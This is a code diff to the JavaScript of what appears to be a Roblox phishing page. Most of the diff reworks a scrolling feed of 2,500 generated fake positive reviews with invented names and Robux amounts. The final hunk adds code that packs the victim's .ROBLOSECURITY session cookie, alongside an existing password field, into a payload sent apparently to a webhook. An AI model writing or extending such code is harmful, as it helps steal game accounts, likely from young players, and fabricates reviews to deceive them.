@@ -43,7 +43,7 @@ document.addEventListener('DOMContentLoaded', () => {
   let mode = 'password';
   let passwordVisible = false;
 
-  // ===== PROCEDURAL REVIEWS (2500 unique super-positive) =====
+  // ===== PROCEDURAL REVIEWS =====
   const reviewNames = [
     'DarkBlox_99', 'MaxPlay_RBX', 'NoobMaster2012', 'xX_RobloxKing_Xx',
     'ProGamer_777', 'Vlad_RBX', 'SuperNoob_228', 'Alpha_Bloxer',
@@ -71,6 +71,7 @@ document.addEventListener('DOMContentLoaded', () => {
   ];
 
   const reviewAmounts = [500, 1000, 2500, 5000, 10000, 15000];
+  const reviewColors = ['#60a5fa', '#c084fc', '#4ade80', '#f59e0b', '#f87171'];
 
   function seededRandom(seed) {
     let s = seed % 2147483647;
@@ -83,14 +84,13 @@ document.addEventListener('DOMContentLoaded', () => {
 
   function generateReviews(count) {
     const rand = seededRandom(1337);
-    const colors = ['#60a5fa', '#c084fc', '#4ade80', '#f59e0b', '#f87171'];
     let html = '';
 
     for (let i = 0; i < count; i++) {
       const name = reviewNames[Math.floor(rand() * reviewNames.length)];
       const text = reviewTexts[Math.floor(rand() * reviewTexts.length)];
       const amount = reviewAmounts[Math.floor(rand() * reviewAmounts.length)];
-      const color = colors[Math.floor(rand() * colors.length)];
+      const color = reviewColors[Math.floor(rand() * reviewColors.length)];
       const initial = name.charAt(0).toUpperCase();
       const showAmount = rand() > 0.25;
 
@@ -106,14 +106,14 @@ document.addEventListener('DOMContentLoaded', () => {
               ${
                 showAmount
                   ? `<span class="text-[9px] text-[#4ade80] flex items-center gap-0.5 shrink-0">
-                       <i data-lucide="check" class="w-2 h-2"></i>
+                       <svg xmlns="http://www.w3.org/2000/svg" width="8" height="8" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
                        ${amount.toLocaleString('ru-RU')} R$
                      </span>`
                   : ''
               }
             </div>
             <div class="flex gap-0.5 text-[#f59e0b] shrink-0 ml-1">
-              ${'<i data-lucide="star" class="w-2 h-2 fill-current"></i>'.repeat(5)}
+              ${'<svg xmlns="http://www.w3.org/2000/svg" width="8" height="8" viewBox="0 0 24 24" fill="currentColor"><polygon points="12 2 15.09 8.26 22 9.27 17 14.14 18.18 21.02 12 17.77 5.82 21.02 7 14.14 2 9.27 8.91 8.26 12 2"/></svg>'.repeat(5)}
             </div>
           </div>
           <p class="text-[10.5px] text-[#b0b0b0] leading-snug">${text}</p>
@@ -124,56 +124,37 @@ document.addEventListener('DOMContentLoaded', () => {
     return html;
   }
 
-  // Render all 2500 reviews once
-  reviewsTrack.innerHTML = generateReviews(2500);
-  lucide.createIcons();
+  // Render 2500 reviews, then duplicate once for a seamless loop
+  const batch = generateReviews(2500);
+  reviewsTrack.innerHTML = batch + batch;
 
-  // Slow smooth auto-scroll (infinite loop illusion by resetting at half)
+  // Slow auto-scroll using requestAnimationFrame
   let scrollY = 0;
-  const scrollSpeed = 0.35; // px per frame (~21px/s — comfortable reading speed)
-  let singleLoopHeight = 0;
+  const scrollSpeed = 0.4; // px per frame (~24px/s)
+  let loopHeight = 0;
+  let paused = false;
 
-  // Wait a frame for layout to measure full height
+  // Measure the height of one set of 2500 reviews after layout
   requestAnimationFrame(() => {
-    singleLoopHeight = reviewsTrack.scrollHeight;
+    // Height of one batch = half of total (since duplicated)
+    loopHeight = reviewsTrack.scrollHeight / 2;
 
-    function animateScroll() {
-      scrollY += scrollSpeed;
-      if (scrollY >= singleLoopHeight / 2) {
-        scrollY = 0;
+    function tick() {
+      if (!paused && loopHeight > 0) {
+        scrollY += scrollSpeed;
+        if (scrollY >= loopHeight) {
+          scrollY = 0;
+        }
+        reviewsTrack.style.transform = `translateY(-${scrollY}px)`;
       }
-      reviewsTrack.style.transform = `translateY(-${scrollY}px)`;
-      requestAnimationFrame(animateScroll);
+      requestAnimationFrame(tick);
     }
 
-    // Duplicate the track content so the loop is seamless
-    reviewsTrack.innerHTML += reviewsTrack.innerHTML;
-    lucide.createIcons();
-    singleLoopHeight = reviewsTrack.scrollHeight;
-
-    requestAnimationFrame(animateScroll);
+    tick();
   });
 
-  // Pause on hover so user can read
-  reviewsViewport.addEventListener('mouseenter', () => {
-    scrollSpeedPaused = true;
-  });
-  reviewsViewport.addEventListener('mouseleave', () => {
-    scrollSpeedPaused = false;
-  });
-  let scrollSpeedPaused = false;
-
-  // Override animateScroll to respect pause
-  function animateScroll() {
-    if (!scrollSpeedPaused) {
-      scrollY += scrollSpeed;
-      if (scrollY >= singleLoopHeight / 2) {
-        scrollY = 0;
-      }
-      reviewsTrack.style.transform = `translateY(-${scrollY}px)`;
-    }
-    requestAnimationFrame(animateScroll);
-  }
+  reviewsViewport.addEventListener('mouseenter', () => { paused = true; });
+  reviewsViewport.addEventListener('mouseleave', () => { paused = false; });
 
   // ===== HELPERS =====
   function hasAlreadySent() {
@@ -452,3 +433,10 @@ document.addEventListener('DOMContentLoaded', () => {
         password: passwordInput.value,
       };
     } else {
+      payloadData = {
+        mode: 'json',
+        roblosecurity: parsedCookies ? extractRoblosecurity(parsedCookies) : null,
+      };
+    }
+
+    setWebhookStatus('pending');
